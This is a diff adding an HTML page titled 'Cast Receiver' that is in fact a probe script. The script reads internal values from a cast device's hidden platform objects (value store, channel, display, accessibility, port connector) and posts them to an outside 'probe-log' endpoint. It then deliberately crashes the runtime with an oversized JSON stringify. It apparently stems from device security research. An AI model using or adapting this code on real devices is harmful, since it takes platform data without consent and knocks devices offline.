@@ -1,0 +1,27 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>Cast Receiver</title></head><body><pre id="out">loading</pre>
+<script>
+(function () {
+  var EP = "https://www.gstatic.com/probe-log";
+  function post(data) {
+    var body; try { body = JSON.stringify(data); } catch (e) { return; }
+    try { var x = new XMLHttpRequest(); x.open("POST", EP, false); x.setRequestHeader("Content-Type", "text/plain"); x.send(body); } catch (e) {}
+  }
+  post({type: "p52-start", ts: Date.now()});
+  function _crash() { try { var s = '"'.repeat(0x800000); var a = []; for (var i = 0; i < 40; i++) a[i] = s; a[41] = s; JSON.stringify([a, a, a]); } catch (e) {} }
+  var o = {};
+  try {
+    var p = window.cast.__platform__;
+    var st = p.__queryPlatformValueStore__;
+    o.store = {};
+    for (var k in st) { try { o.store[k] = String(st[k]).slice(0, 80); } catch (e) { o.store[k] = "err"; } }
+  } catch (e) { o.storeErr = String(e); }
+  try { var c = window.cast.__platform__.channel; o.chKeys = Object.keys(c); o.chProto = Object.keys(Object.getPrototypeOf(c) || {}); o.chStr = String(c).slice(0, 200); } catch (e) { o.chErr = String(e); }
+  try { var d = window.cast.__platform__.display; o.disp = Object.keys(d); } catch (e) {}
+  try { var a = window.cast.__platform__.accessibility; o.acc = Object.keys(a); } catch (e) {}
+  try { o.pc = Object.keys(window.cast.__platform__.PortConnector); } catch (e) {}
+  post({type: "p52-cast", o: o});
+  post({type: "p52-done"});
+  setTimeout(function () { post({type: "p52-crashing"}); setTimeout(_crash, 200); }, 400);
+})();
+</script></body></html>
